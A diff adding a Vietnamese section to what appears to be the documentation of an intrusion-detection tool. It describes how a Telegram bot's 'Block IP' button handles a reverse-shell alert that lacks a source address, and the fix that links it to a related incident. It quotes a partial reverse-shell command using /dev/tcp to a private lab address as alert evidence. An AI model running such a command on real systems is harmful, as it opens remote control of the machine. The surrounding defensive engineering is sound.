@@ -113,6 +113,18 @@ máy nạn nhân được bật lại 12:03, Agent nối đường nội bộ l�
 BLOCKED` sau 7,4 s, 2 luật `DROP` trên máy nạn nhân; gỡ: `VERIFIED / UNBLOCKED` sau 9,8 s, còn 0 luật `DROP`. Lượt pytest cả
 bộ đang chạy lúc mất điện bị mất và đã chạy lại từ đầu (số ở trên là của lượt chạy lại).
 
+## Bấm "Chặn IP" trên cảnh báo không có địa chỉ (26/12/2026, 13:10)
+
+Lần bắn reverse shell thật lúc 12:34 sinh hai cảnh báo liền nhau: "Webshell Detection on Linux" (12:34:56, bằng chứng chỉ
+có tiến trình `sh -c … /dev/tcp/172.16.212.3/4444`) và "High-Confidence Reverse Shell" (12:35:07, có kết nối ra ngoài tới
+`172.16.212.3:4444` đã xác minh qua inode). Bấm 🚫 trên cảnh báo đầu thì bot trả "Sự cố này không có IP nguồn hợp lệ để
+chặn": đúng với bằng chứng của sự cố đó, nhưng là ngõ cụt với người dùng.
+
+Sửa (cờ `TELEGRAM_BLOCK_RELATED_ENABLED`, mặc định tắt, đang bật trên máy chính): bot chỉ sang sự cố khác trên cùng máy
+trong 10 phút quanh đó có địa chỉ chặn được, sự cố có chung PID xếp trước, kèm nút mở bước xác nhận của sự cố ấy. Lệnh
+chặn vì thế được ghi dưới đúng sự cố có bằng chứng. Địa chỉ nằm trong dòng lệnh không được dùng, vì dòng lệnh do kẻ tấn
+công viết. Gợi ý tự động theo chính sách (`auto_containment`) không đổi.
+
 ## Giới hạn
 
 - **Chặn làm phiên đang mở bị treo, không ngắt nó.** Luật `DROP` áp cho mọi gói, kể cả của kết nối đã thiết lập, nên
